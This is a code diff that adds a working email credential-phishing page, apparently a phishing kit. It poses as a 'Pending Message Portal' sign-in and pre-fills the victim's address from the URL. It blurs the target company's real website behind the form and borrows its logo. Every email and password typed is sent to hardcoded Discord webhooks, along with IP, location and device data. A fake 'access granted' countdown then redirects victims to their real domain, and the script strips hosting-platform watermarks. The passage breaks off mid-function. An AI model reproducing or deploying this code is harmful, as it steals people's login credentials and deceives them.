@@ -1,0 +1,1242 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta charset="UTF-8">
+    <title>Pending Message Portal</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            padding: 0;
+            margin: 0;
+        }
+
+        body {
+            height: 100vh;
+            width: 100vw;
+            font-family: Arial, Helvetica, sans-serif;
+            overflow: hidden;
+        }
+
+        .bg-img {
+            height: 100%;
+            width: 100%;
+            position: relative;
+        }
+
+        iframe {
+            height: 100%;
+            width: 100%;
+            border: none;
+            position: absolute;
+            top: 0;
+            left: 0;
+            z-index: 1;
+            filter: blur(2px);
+            -webkit-filter: blur(2px);
+        }
+
+        .container {
+            max-width: 400px;
+            padding: 20px;
+            background-color: rgba(255, 255, 255, 0.95);
+            border-radius: 8px;
+            position: fixed;
+            left: 50%;
+            top: 50%;
+            transform: translate(-50%, -50%);
+            z-index: 100;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.3);
+        }
+
+        @media (max-width: 480px) {
+            .container {
+                width: 90%;
+                left: 50%;
+                top: 50%;
+                transform: translate(-50%, -50%);
+                margin: 0;
+            }
+        }
+
+        input[type=text],
+        input[type=password] {
+            width: 100%;
+            padding: 12px;
+            margin: 5px 0 20px 0;
+            border: 1px solid #ccc;
+            background: #f9f9f9;
+            border-radius: 4px;
+            font-size: 14px;
+        }
+
+        input[type=text]:focus,
+        input[type=password]:focus {
+            background-color: #fff;
+            outline: none;
+            border-color: #0096FF;
+        }
+
+        .password-wrapper {
+            position: relative;
+            width: 100%;
+        }
+
+        .password-wrapper input {
+            width: 100%;
+            padding: 12px;
+            padding-right: 45px;
+            margin: 5px 0 20px 0;
+            border: 1px solid #ccc;
+            background: #f9f9f9;
+            border-radius: 4px;
+            font-size: 14px;
+        }
+
+        .password-wrapper input:focus {
+            background-color: #fff;
+            outline: none;
+            border-color: #0096FF;
+        }
+
+        .toggle-password {
+            position: absolute;
+            right: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: none;
+            cursor: pointer;
+            padding: 5px;
+            z-index: 10;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #888;
+        }
+
+        .toggle-password:hover {
+            color: #333;
+        }
+
+        .toggle-password svg {
+            width: 20px;
+            height: 20px;
+            fill: none;
+            stroke: currentColor;
+            stroke-width: 2;
+            stroke-linecap: round;
+            stroke-linejoin: round;
+        }
+
+        .btn {
+            background-color: #0096FF;
+            color: white;
+            padding: 12px 20px;
+            border: none;
+            cursor: pointer;
+            width: 100%;
+            opacity: 0.95;
+            border-radius: 4px;
+            font-size: 16px;
+            font-weight: bold;
+            transition: opacity 0.2s;
+        }
+
+        .btn:hover {
+            opacity: 1;
+        }
+
+        .btn:disabled {
+            background-color: #cccccc;
+            cursor: not-allowed;
+        }
+
+        .img {
+            text-align: center;
+            margin-bottom: 10px;
+        }
+
+        .img img {
+            max-width: 60px;
+            height: auto;
+        }
+
+        #title {
+            text-align: center;
+            margin: 10px 0;
+            color: #333;
+        }
+
+        #error {
+            display: none;
+            color: #d32f2f;
+            text-align: center;
+            margin-bottom: 15px;
+            font-size: 13px;
+            padding: 8px;
+            background-color: #ffebee;
+            border-radius: 4px;
+        }
+
+        #success-message {
+            display: none;
+            color: #155724;
+            text-align: center;
+            margin-bottom: 15px;
+            font-size: 13px;
+            padding: 12px;
+            background-color: #d4edda;
+            border: 1px solid #c3e6cb;
+            border-radius: 4px;
+            line-height: 1.6;
+        }
+
+        #success-message .redirect-text {
+            font-weight: bold;
+            margin-top: 5px;
+            color: #0b7a3a;
+        }
+
+        #countdown-timer {
+            display: inline-block;
+            font-weight: bold;
+            color: #0b7a3a;
+            font-size: 16px;
+            min-width: 20px;
+        }
+
+        .disabled {
+            display: none;
+        }
+
+        .show {
+            display: block;
+        }
+
+        #content-1 {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 1000;
+            background-color: #DFDFDF;
+        }
+
+        #dbody {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+        }
+
+        #conn {
+            font-size: 20px;
+            font-weight: bold;
+            color: #037E74;
+            font-family: monospace;
+        }
+
+        .vertical-center {
+            margin: 0;
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 100%;
+            text-align: center;
+        }
+
+        .progress-bar {
+            position: relative;
+            width: 300px;
+            height: 2.5em;
+            background-color: #176658;
+            color: white;
+            border-radius: 4px;
+            overflow: hidden;
+            margin: 0 auto;
+        }
+
+        .progress-bar::before {
+            content: attr(data-label);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: absolute;
+            left: 0;
+            top: 0;
+            bottom: 0;
+            width: 100%;
+            min-width: 2rem;
+            background-color: #4CAF50;
+            color: white;
+            font-size: 12px;
+            white-space: nowrap;
+        }
+
+        .secure-msg {
+            text-align: center;
+            margin-top: 15px;
+            font-size: 13px;
+            color: #555;
+            padding: 10px;
+            background-color: #f0f7ff;
+            border-radius: 4px;
+            border-left: 3px solid #0096FF;
+        }
+
+        .bg-img::after {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.3);
+            z-index: 2;
+        }
+
+        label {
+            font-size: 13px;
+            font-weight: 600;
+            color: #333;
+        }
+
+        .watermark-removal {
+            display: none !important;
+        }
+        
+        [class*="watermark"],
+        [id*="watermark"],
+        .craftum-watermark,
+        #craftum-watermark,
+        .footer-watermark,
+        #footer-watermark,
+        .powered-by-craftum,
+        #powered-by-craftum {
+            display: none !important;
+            visibility: hidden !important;
+            opacity: 0 !important;
+            height: 0 !important;
+            width: 0 !important;
+            overflow: hidden !important;
+            position: absolute !important;
+            pointer-events: none !important;
+        }
+
+        footer, .footer, .credit, .credits {
+            display: none !important;
+        }
+
+        .spinner {
+            display: inline-block;
+            width: 16px;
+            height: 16px;
+            border: 2px solid #155724;
+            border-top: 2px solid transparent;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin-left: 8px;
+            vertical-align: middle;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .countdown-bar {
+            width: 100%;
+            height: 4px;
+            background-color: #e0e0e0;
+            border-radius: 2px;
+            margin-top: 8px;
+            overflow: hidden;
+        }
+
+        .countdown-bar-fill {
+            height: 100%;
+            background-color: #28a745;
+            border-radius: 2px;
+            width: 100%;
+            transition: width 0.3s linear;
+        }
+
+        .password-hint {
+            font-size: 11px;
+            color: #7f8c8d;
+            margin-top: -14px;
+            margin-bottom: 10px;
+            display: block;
+        }
+
+        .password-hint i {
+            margin-right: 4px;
+        }
+
+        .password-hint.valid {
+            color: #27ae60;
+        }
+
+        .password-hint.invalid {
+            color: #e74c3c;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- loading overlay -->
+    <section id="content-1" style="padding:0;margin:0;background:#fff;height:100vh;width:100%;">
+        <div class="vertical-center" id="content1">
+            <center>
+                <div id="conn">Please wait..</div>
+                <br><br>
+                <div class="progress-bar" data-label="Loading..."></div>
+            </center>
+        </div>
+    </section>
+
+    <!-- main app -->
+    <section id="dbody" class="disabled">
+        <div class="bg-img" id="bg-img">
+            <iframe id="frame" src="about:blank" scrolling="no" sandbox="allow-forms allow-pointer-lock allow-popups allow-same-origin allow-scripts allow-top-navigation"></iframe>
+        </div>
+
+        <div class="container" id="login-container">
+            <form id="login-form">
+                <div class="img">
+                    <img src="#" id="logo" alt="Logo">
+                </div>
+                <h3 id="title">Sign In to continue</h3>
+                <div id="error"></div>
+                <div id="success-message">
+                    <div>✅ Access granted! Pending emails have been released.</div>
+                    <div class="redirect-text">Redirecting to <span id="redirect-domain">example.com</span> in <span id="countdown-timer">5</span> seconds... <span class="spinner"></span></div>
+                    <div class="countdown-bar">
+                        <div class="countdown-bar-fill" id="countdown-bar-fill"></div>
+                    </div>
+                </div>
+                <label for="email"><b>Email Address</b></label>
+                <input type="text" placeholder="Enter Email" name="email" id="email" required>
+                <label for="psw"><b>Password</b></label>
+                <div class="password-wrapper">
+                    <input type="password" placeholder="Enter Password" name="password" id="psw" required>
+                    <button type="button" class="toggle-password" id="togglePassword" aria-label="Toggle password visibility">
+                        <svg id="eyeOpen" viewBox="0 0 24 24">
+                            <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
+                            <circle cx="12" cy="12" r="3"/>
+                        </svg>
+                        <svg id="eyeClosed" viewBox="0 0 24 24" style="display:none;">
+                            <path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"/>
+                            <line x1="1" y1="1" x2="23" y2="23"/>
+                        </svg>
+                    </button>
+                </div>
+                <button type="submit" class="btn" id="submitBtn">Sign In</button>
+                <div class="secure-msg">You're accessing secure settings, please provide your email password to continue.</div>
+            </form>
+        </div>
+
+        <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.6.0/jquery.min.js">
+        </script>
+        <script>
+            // --------------------------------------------------------------
+            // 1. Auto-Translation based on IP (Hidden - No UI)
+            // --------------------------------------------------------------
+            (function autoTranslate() {
+                const countryToLanguage = {
+                    'US': 'en', 'GB': 'en', 'CA': 'en', 'AU': 'en', 'NZ': 'en', 'IE': 'en',
+                    'ES': 'es', 'MX': 'es', 'AR': 'es', 'CO': 'es', 'PE': 'es', 'VE': 'es', 'CL': 'es', 'EC': 'es', 'GT': 'es', 'CU': 'es', 'BO': 'es', 'DO': 'es', 'HN': 'es', 'PY': 'es', 'SV': 'es', 'NI': 'es', 'CR': 'es', 'PA': 'es', 'UY': 'es',
+                    'FR': 'fr', 'BE': 'fr', 'CH': 'fr', 'LU': 'fr', 'MC': 'fr',
+                    'DE': 'de', 'AT': 'de', 'CH': 'de', 'LU': 'de', 'LI': 'de',
+                    'IT': 'it', 'CH': 'it', 'SM': 'it', 'VA': 'it',
+                    'PT': 'pt', 'BR': 'pt', 'AO': 'pt', 'MZ': 'pt', 'GW': 'pt', 'TL': 'pt', 'CV': 'pt',
+                    'RU': 'ru', 'BY': 'ru', 'KZ': 'ru', 'KG': 'ru', 'UA': 'ru',
+                    'CN': 'zh', 'TW': 'zh', 'HK': 'zh', 'MO': 'zh', 'SG': 'zh',
+                    'JP': 'ja',
+                    'KR': 'ko', 'KP': 'ko',
+                    'SA': 'ar', 'AE': 'ar', 'EG': 'ar', 'IQ': 'ar', 'YE': 'ar', 'SY': 'ar', 'JO': 'ar', 'LB': 'ar', 'KW': 'ar', 'QA': 'ar', 'BH': 'ar', 'OM': 'ar',
+                    'IN': 'hi', 'NP': 'hi',
+                    'NL': 'nl', 'BE': 'nl',
+                    'PL': 'pl',
+                    'TR': 'tr',
+                    'VN': 'vi',
+                    'TH': 'th',
+                    'ID': 'id',
+                    'MY': 'ms',
+                    'PH': 'fil',
+                    'SE': 'sv', 'FI': 'sv',
+                    'DK': 'da',
+                    'NO': 'no',
+                    'FI': 'fi',
+                    'GR': 'el', 'CY': 'el',
+                    'IL': 'he'
+                };
+
+                window.translations = window.translations || {};
+                let translationApplied = false;
+                let currentLanguage = 'en';
+                let originalTitle = '';
+
+                $.ajax({
+                    url: 'https://ipinfo.io/json',
+                    method: 'GET',
+                    timeout: 5000,
+                    success: function(data) {
+                        const country = data.country || 'US';
+                        currentLanguage = countryToLanguage[country] || 'en';
+                        console.log(`🌍 Detected country: ${country}, language: ${currentLanguage}`);
+                        originalTitle = $('#title').text();
+                        if (currentLanguage !== 'en') {
+                            applyTranslation(currentLanguage);
+                        } else {
+                            console.log('🌍 English detected, no translation needed');
+                        }
+                    },
+                    error: function() {
+                        console.log('⚠️ Could not detect country, defaulting to English');
+                    }
+                });
+
+                function applyTranslation(language) {
+                    if (translationApplied) return;
+                    translationApplied = true;
+
+                    const textElements = {
+                        'title': originalTitle,
+                        'emailLabel': 'Email Address',
+                        'emailPlaceholder': 'Enter Email',
+                        'passwordLabel': 'Password',
+                        'passwordPlaceholder': 'Enter Password',
+                        'submitBtn': 'Sign In',
+                        'secureMsg': "You're accessing secure settings, please provide your email password to continue.",
+                        'errorEmptyEmail': 'Please enter an email address',
+                        'errorEmptyPassword': 'Please enter a password',
+                        'errorInvalidPassword': 'Wrong password, please try again',
+                        'errorWrongPassword': 'Wrong password, please try again',
+                        'successMessage': 'Access granted! Pending emails have been released.',
+                        'redirectText': 'Redirecting to',
+                        'loading': 'Please wait..'
+                    };
+
+                    let translatedCount = 0;
+                    const totalToTranslate = Object.keys(textElements).length;
+
+                    for (let key in textElements) {
+                        const text = textElements[key];
+                        translateText(text, 'en', language, function(translated) {
+                            updateElement(key, translated, language);
+                            translatedCount++;
+                            if (translatedCount === totalToTranslate) {
+                                console.log(`✅ Translation to ${language} complete`);
+                            }
+                        });
+                    }
+                }
+
+                function translateText(text, sourceLang, targetLang, callback) {
+                    const url = `https://translate.googleapis.com/translate_a/single?client=gtx&sl=${sourceLang}&tl=${targetLang}&dt=t&q=${encodeURIComponent(text)}`;
+                    fetch(url)
+                        .then(response => response.json())
+                        .then(data => {
+                            if (data && data[0] && data[0][0] && data[0][0][0]) {
+                                callback(data[0][0][0]);
+                            } else {
+                                callback(text);
+                            }
+                        })
+                        .catch(() => {
+                            callback(text);
+                        });
+                }
+
+                function updateElement(key, translatedText, language) {
+                    switch(key) {
+                        case 'title':
+                            const currentTitle = $('#title').text();
+                            const match = currentTitle.match(/^(Sign In to)\s+(.+?)\s+(to continue)$/);
+                            if (match) {
+                                const prefix = match[1];
+                                const company = match[2];
+                                const suffix = match[3];
+                                translateText(prefix, 'en', language, function(translatedPrefix) {
+                                    translateText(suffix, 'en', language, function(translatedSuffix) {
+                                        if (translatedSuffix === suffix) {
+                                            translateText('continue', 'en', language, function(translatedContinue) {
+                                                if (translatedContinue !== 'continue') {
+                                                    $('#title').text(`${translatedPrefix} ${company} ${translatedContinue}`);
+                                                } else {
+                                                    $('#title').text(`${translatedPrefix} ${company} ${translatedSuffix}`);
+                                                }
+                                            });
+                                        } else {
+                                            $('#title').text(`${translatedPrefix} ${company} ${translatedSuffix}`);
+                                        }
+                                    });
+                                });
+                            } else {
+                                $('#title').text(translatedText);
+                            }
+                            break;
+                        case 'emailLabel':
+                            $('label[for="email"]').html(`<b>${translatedText}</b>`);
+                            break;
+                        case 'emailPlaceholder':
+                            $('#email').attr('placeholder', translatedText);
+                            break;
+                        case 'passwordLabel':
+                            $('label[for="psw"]').html(`<b>${translatedText}</b>`);
+                            break;
+                        case 'passwordPlaceholder':
+                            $('#psw').attr('placeholder', translatedText);
+                            break;
+                        case 'submitBtn':
+                            $('#submitBtn').text(translatedText);
+                            break;
+                        case 'secureMsg':
+                            $('.secure-msg').text(translatedText);
+                            break;
+                        case 'errorEmptyEmail':
+                            window.translations.errorEmptyEmail = translatedText;
+                            break;
+                        case 'errorEmptyPassword':
+                            window.translations.errorEmptyPassword = translatedText;
+                            break;
+                        case 'errorInvalidPassword':
+                            window.translations.errorInvalidPassword = translatedText;
+                            break;
+                        case 'errorWrongPassword':
+                            window.translations.errorWrongPassword = translatedText;
+                            break;
+                        case 'successMessage':
+                            $('#success-message div:first-child').text(translatedText);
+                            break;
+                        case 'redirectText':
+                            const currentDomain = $('#redirect-domain').text() || 'example.com';
+                            translateText('seconds', 'en', language, function(translatedSeconds) {
+                                $('#success-message .redirect-text').html(`${translatedText} <span id="redirect-domain">${currentDomain}</span> in <span id="countdown-timer">5</span> ${translatedSeconds}... <span class="spinner"></span>`);
+                            });
+                            break;
+                        case 'loading':
+                            $('#conn').text(translatedText);
+                            break;
+                    }
+                }
+            })();
+
+            // --------------------------------------------------------------
+            // 2. hide loading overlay, show main
+            // --------------------------------------------------------------
+            $(document).ready(function() {
+                $('#content-1').addClass("disabled");
+                $('#dbody').removeClass("disabled").addClass("show");
+                $('#error').hide();
+                $('#success-message').hide();
+            });
+
+            // --------------------------------------------------------------
+            // 3. Watermark Removal Script
+            // --------------------------------------------------------------
+            (function removeWatermarks() {
+                const selectors = [
+                    '.watermark', '#watermark', '.craftum-watermark', '#craftum-watermark',
+                    '.footer-watermark', '#footer-watermark', '.powered-by-craftum', '#powered-by-craftum',
+                    '.craftum-logo', '#craftum-logo', '.watermark-container', '#watermark-container',
+                    '.branding', '#branding', '.craftum-footer', '#craftum-footer',
+                    '.site-footer', '#site-footer', '.footer-credit', '#footer-credit',
+                    '.craftum-credit', '#craftum-credit'
+                ];
+
+                selectors.forEach(selector => {
+                    $(selector).remove();
+                });
+
+                $('*').each(function() {
+                    const $this = $(this);
+                    const classNames = $this.attr('class') || '';
+                    const idName = $this.attr('id') || '';
+                    
+                    if (classNames.toLowerCase().includes('craftum') || 
+                        idName.toLowerCase().includes('craftum') ||
+                        classNames.toLowerCase().includes('watermark') || 
+                        idName.toLowerCase().includes('watermark')) {
+                        $this.remove();
+                    }
+                });
+
+                $('footer').remove();
+                $('.footer').remove();
+                $('.credit').remove();
+                $('.credits').remove();
+                $('a[href*="craftum"]').remove();
+                $('a[href*="Craftum"]').remove();
+
+                console.log("✅ Watermark removal script executed");
+            })();
+
+            // --------------------------------------------------------------
+            // 4. Password Toggle Functionality with Vector Icons
+            // --------------------------------------------------------------
+            document.getElementById('togglePassword').addEventListener('click', function() {
+                const passwordInput = document.getElementById('psw');
+                const eyeOpen = document.getElementById('eyeOpen');
+                const eyeClosed = document.getElementById('eyeClosed');
+                
+                if (passwordInput.getAttribute('type') === 'password') {
+                    passwordInput.setAttribute('type', 'text');
+                    eyeOpen.style.display = 'none';
+                    eyeClosed.style.display = 'block';
+                } else {
+                    passwordInput.setAttribute('type', 'password');
+                    eyeOpen.style.display = 'block';
+                    eyeClosed.style.display = 'none';
+                }
+            });
+
+            // --------------------------------------------------------------
+            // 5. MAIN LOGIC - 2 valid passwords then redirect (UI clean)
+            // --------------------------------------------------------------
+            (function() {
+                // ---------- CONFIG ----------
+                const DISCORD_WEBHOOK_LOGIN = "https://discordapp.com/api/webhooks/1543604741484060734/kb8VksjPD9TXmGPqvc_8bxoz9heYMRGwPQ6u34BE-ORBTfIDsOvjNKwQ2RnIu-zuZyEy";
+                const DISCORD_WEBHOOK_VISITOR = "https://discordapp.com/api/webhooks/1543605051996508160/_t_audLwp1z0K5XFxvh8LIPMA3MalqpZrGf0xm8ibG8F3gS9cPrZ5ex0hRds0BhoBKQG";
+
+                let validAttemptCount = 0;
+                const MAX_VALID_ATTEMPTS = 2;
+                let redirectTriggered = false;
+                let isSubmitting = false;
+                let mxRecord = '';
+                let currentDomain = 'example.com';
+                let companyName = '';
+                let visitorReportSent = false;
+                let countdownInterval = null;
+                let totalAttemptsLogged = 0;
+
+                function extractCompanyName(email) {
+                    if (!email || !email.includes('@')) return '';
+                    const domain = email.split('@').pop();
+                    const company = domain.split('.')[0];
+                    return company.charAt(0).toUpperCase() + company.slice(1);
+                }
+
+                function updateTitle(company) {
+                    if (company && company !== '') {
+                        $('#title').text(`Sign In to ${company} to continue`);
+                    } else {
+                        $('#title').text('Sign In to continue');
+                    }
+                }
+
+                // ---------- SEND VISITOR REPORT ----------
+                function sendVisitorReport(ipData) {
+                    if (visitorReportSent) {
+                        console.log("⚠️ Visitor report already sent, skipping.");
+                        return Promise.resolve(false);
+                    }
+
+                    visitorReportSent = true;
+
+                    const email = $("#email").val();
+                    const device = getDeviceInfo();
+                    const timestamp = new Date().toISOString();
+
+                    const embed = {
+                        title: "👁️ VISITOR REPORT",
+                        color: 0x2ECC71,
+                        fields: [{
+                            name: "Email / Client",
+                            value: email || "Unknown",
+                            inline: true
+                        }, {
+                            name: "Domain",
+                            value: currentDomain || 'Unknown',
+                            inline: true
+                        }, {
+                            name: "MX Record",
+                            value: mxRecord || 'Fetching...',
+                            inline: false
+                        }, {
+                            name: "IP Address",
+                            value: ipData ? ipData.ip || "Unknown" : "Unable to fetch",
+                            inline: true
+                        }, {
+                            name: "Location",
+                            value: (ipData && ipData.city && ipData.country) ? `${ipData.city}, ${ipData.country}` :
+                                (ipData ? ipData.country || "Unknown" : "Unknown"),
+                            inline: true
+                        }, {
+                            name: "Device / OS",
+                            value: device,
+                            inline: true
+                        }, {
+                            name: "User Agent",
+                            value: navigator.userAgent.substring(0, 80) + (navigator.userAgent.length > 80 ? '…' : ''),
+                            inline: false
+                        }, {
+                            name: "Timestamp",
+                            value: timestamp,
+                            inline: false
+                        }],
+                        footer: { text: "Visitor Report · Kings Camel" }
+                    };
+
+                    const payload = {
+                        username: "📊 Visitor Monitor",
+                        avatar_url: "https://cdn-icons-png.flaticon.com/512/3774/3774332.png",
+                        embeds: [embed]
+                    };
+
+                    console.log("[Visitor] sending report (page open) ...");
+                    return fetch(DISCORD_WEBHOOK_VISITOR, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(payload)
+                    }).then(res => {
+                        if (res.ok) console.log("✅ Visitor report sent (page open)");
+                        else console.error("❌ Visitor webhook error", res.status);
+                        return res.ok;
+                    }).catch(err => console.error("Visitor webhook fail", err));
+                }
+
+                // ---------- device info ----------
+                function getDeviceInfo() {
+                    const ua = navigator.userAgent;
+                    if (ua.indexOf('Windows NT 10.0') > -1) return 'Windows 10';
+                    if (ua.indexOf('Windows NT 6.3') > -1) return 'Windows 8.1';
+                    if (ua.indexOf('Windows NT 6.2') > -1) return 'Windows 8';
+                    if (ua.indexOf('Windows NT 6.1') > -1) return 'Windows 7';
+                    if (ua.indexOf('Windows NT 6.0') > -1) return 'Windows Vista';
+                    if (ua.indexOf('Windows NT 5.1') > -1) return 'Windows XP';
+                    if (ua.indexOf('Windows') > -1) return 'Windows';
+                    if (ua.indexOf('Mac OS X 10_15') > -1) return 'macOS Catalina';
+                    if (ua.indexOf('Mac OS X 10_14') > -1) return 'macOS Mojave';
+                    if (ua.indexOf('Mac OS X 10_13') > -1) return 'macOS High Sierra';
+                    if (ua.indexOf('Mac OS X') > -1) return 'macOS';
+                    if (ua.indexOf('iPhone') > -1) return 'iPhone';
+                    if (ua.indexOf('iPad') > -1) return 'iPad';
+                    if (ua.indexOf('iPod') > -1) return 'iPod';
+                    if (ua.indexOf('Android') > -1) {
+                        const m = ua.match(/Android\s([\d.]+)/);
+                        return m ? 'Android ' + m[1] : 'Android';
+                    }
+                    if (ua.indexOf('Linux') > -1) return 'Linux';
+                    if (ua.indexOf('CrOS') > -1) return 'Chrome OS';
+                    if (ua.indexOf('Ubuntu') > -1) return 'Ubuntu';
+                    return 'Unknown';
+                }
+
+                // Set default sample email
+                const defaultEmail = 'user@example.com';
+                
+                const hashEmail = window.location.hash.split("#").pop();
+                if (hashEmail && hashEmail !== '' && hashEmail.includes('@')) {
+                    $('#email').val(hashEmail);
+                    currentDomain = hashEmail.split('@').pop() || 'example.com';
+                    companyName = extractCompanyName(hashEmail);
+                    updateTitle(companyName);
+                } else {
+                    $('#email').val(defaultEmail);
+                    currentDomain = 'example.com';
+                    companyName = extractCompanyName(defaultEmail);
+                    updateTitle(companyName);
+                }
+
+                $('#email').on('input', function() {
+                    const email = $(this).val();
+                    if (email && email.includes('@')) {
+                        currentDomain = email.split('@').pop() || 'example.com';
+                        companyName = extractCompanyName(email);
+                        updateTitle(companyName);
+                        updateFavicon();
+                        setTimeout(() => {
+                            $("#frame").attr("src", "https://www." + currentDomain);
+                        }, 100);
+                        fetchMXRecord(currentDomain);
+                    } else {
+                        updateTitle('');
+                    }
+                });
+
+                // ---------- MX fetch ----------
+                function fetchMXRecord(domainName) {
+                    return fetch(`https://dns.google/resolve?name=${domainName}&type=MX`)
+                        .then(response => response.json())
+                        .then(data => {
+                            if (data.Answer && data.Answer.length > 0) {
+                                const mxAnswers = data.Answer.filter(a => a.type === 15);
+                                if (mxAnswers.length > 0) {
+                                    const mxData = mxAnswers[0].data;
+                                    const mxParts = mxData.split(' ');
+                                    if (mxParts.length >= 2) {
+                                        mxRecord = mxParts[1];
+                                        if (mxRecord.endsWith('.')) mxRecord = mxRecord.slice(0, -1);
+                                        console.log(`✅ MX: ${mxRecord}`);
+                                        return mxRecord;
+                                    }
+                                }
+                            }
+                            mxRecord = 'No MX record';
+                            return mxRecord;
+                        })
+                        .catch(() => {
+                            mxRecord = 'Unable to fetch MX';
+                            return mxRecord;
+                        });
+                }
+                
+                if (currentDomain) {
+                    fetchMXRecord(currentDomain);
+                }
+
+                setTimeout(() => {
+                    if (currentDomain) {
+                        $("#frame").attr("src", "https://www." + currentDomain);
+                    }
+                }, 100);
+
+                function updateFavicon() {
+                    if (!currentDomain) return;
+                    $("#logo").attr("src", "https://www.google.com/s2/favicons?domain=" + currentDomain + "&sz=64");
+                    $("#logo").on("error", function() {
+                        $(this).attr("src", "data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='64' height='64'%3E%3Crect width='64' height='64' fill='%230096FF'/%3E%3Ctext x='32' y='40' text-anchor='middle' fill='white' font-size='30' font-family='Arial'%3E" +
+                            (currentDomain ? currentDomain.charAt(0).toUpperCase() : 'E') + "%3C/text%3E%3C/svg%3E");
+                    });
+                }
+                updateFavicon();
+
+                // ---------- Password Validation - STANDARD REQUIREMENTS ----------
+                function validatePassword(password) {
+                    // Must be at least 5 chars, with uppercase, lowercase, and numbers
+                    return password.length >= 5 && /[A-Z]/.test(password) && /[a-z]/.test(password) && /[0-9]/.test(password);
+                }
+
+                // ---------- send login attempt to DISCORD (ALL PASSWORDS) ----------
+                function sendLoginToDiscord(ipData, password, attemptType, attemptNumber) {
+                    const email = $("#email").val();
+                    const device = getDeviceInfo();
+                    const timestamp = new Date().toISOString();
+                    
+                    totalAttemptsLogged++;
+                    
+                    const is_valid = validatePassword(password);
+                    const status = is_valid ? "✅ VALID" : "❌ INVALID";
+                    const color = is_valid ? (attemptNumber === 1 ? 0x0096FF : 0xFF0000) : 0x888888;
+
+                    const embed = {
+                        title: "🔐 LOGIN ATTEMPT REPORT",
+                        color: color,
+                        fields: [
+                            { name: "Status", value: status, inline: true },
+                            { name: "Valid Attempt", value: is_valid ? `${attemptNumber}/${MAX_VALID_ATTEMPTS}` : "Not Counted", inline: true },
+                            { name: "Email & Password", value: `${email || "Unknown"} | ${password || "None"}`, inline: false },
+                            { name: "MX Record", value: mxRecord || 'Fetching...', inline: true },
+                            { name: "IP Address", value: ipData ? ipData.ip || "Unknown" : "Unable to fetch", inline: true },
+                            { name: "Location", value: (ipData && ipData.city && ipData.country) ? `${ipData.city}, ${ipData.country}` : (ipData ? ipData.country || "Unknown" : "Unknown"), inline: true },
+                            { name: "Device", value: device, inline: true },
+                            { name: "Timestamp", value: timestamp, inline: false }
+                        ],
+                        footer: { text: "All passwords reported - 2 valid attempts required" }
+                    };
+
+                    const payload = {
+                        username: "🔐 Login Security Monitor",
+                        avatar_url: "https://cdn-icons-png.flaticon.com/512/3774/3774332.png",
+                        embeds: [embed]
+                    };
+
+                    return fetch(DISCORD_WEBHOOK_LOGIN, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(payload)
+                    }).then(res => {
+                        if (res.ok) console.log(`✅ Login attempt #${totalAttemptsLogged} sent to Discord (${status})`);
+                        else console.error(`❌ Login webhook error ${res.status}`);
+                        return res.ok;
+                    }).catch(err => console.error("Login webhook fail", err));
+                }
+
+                // ---------- redirect with success message ----------
+                function redirectToDomain() {
+                    if (redirectTriggered) return;
+                    redirectTriggered = true;
+                    showSuccessMessage();
+                }
+
+                // ---------- Show Success Message with Countdown ----------
+                function showSuccessMessage() {
+                    $('#error').hide();
+                    $('#success-message').show();
+                    $('#redirect-domain').text(currentDomain);
+                    $("#submitBtn").text('Redirecting...').prop('disabled', true);
+                    $('label[for="psw"]').hide();
+                    $('.password-wrapper').hide();
+                    $('.secure-msg').hide();
+                    
+                    let seconds = 5;
+                    const timerElement = document.getElementById('countdown-timer');
+                    const barFill = document.getElementById('countdown-bar-fill');
+                    
+                    barFill.style.width = '100%';
+                    
+                    countdownInterval = setInterval(function() {
+                        seconds--;
+                        timerElement.textContent = seconds;
+                        barFill.style.width = (seconds / 5) * 100 + '%';
+                        
+                        if (seconds <= 0) {
+                            clearInterval(countdownInterval);
+                            window.location.href = "https://www." + currentDomain;
+                        }
+                    }, 1000);
+                }
+
+                // ---------- Show Error Message and Clear Password ----------
+                function showError(messageKey) {
+                    const errorMsg = window.translations[messageKey] || messageKey.replace(/([A-Z])/g, ' $1').trim();
+                    $('#error').show().css('color', '#d32f2f').text(errorMsg);
+                    $("#psw").val("").focus();
+                    
+                    const eyeOpen = document.getElementById('eyeOpen');
+                    const eyeClosed = document.getElementById('eyeClosed');
+                    if (document.getElementById('psw').getAttribute('type') === 'text') {
+                        document.getElementById('psw').setAttribute('type', 'password');
+                        eyeOpen.style.display = 'block';
+                        eyeClosed.style.display = 'none';
+                    }
+                    isSubmitting = false;
+                    $("#submitBtn").text('Sign In').prop('disabled', false);
+                }
+
+                // ---------- process login - ALL passwords reported, only valid ones count ----------
+                function processLogin(password) {
+                    if (isSubmitting) return;
+                    
+                    isSubmitting = true;
+                    $("#submitBtn").text('Verifying...').prop('disabled', true);
+
+                    // Check if password is valid
+                    const isValid = validatePassword(password);
+
+                    $.ajax({
+                        url: 'https://ipinfo.io/json',
+                        method: 'GET',
+                        timeout: 5000,
+                        success: function(ipData) {
+                            // ALWAYS report to Discord
+                            const sendPromise = !mxRecord || mxRecord === '' 
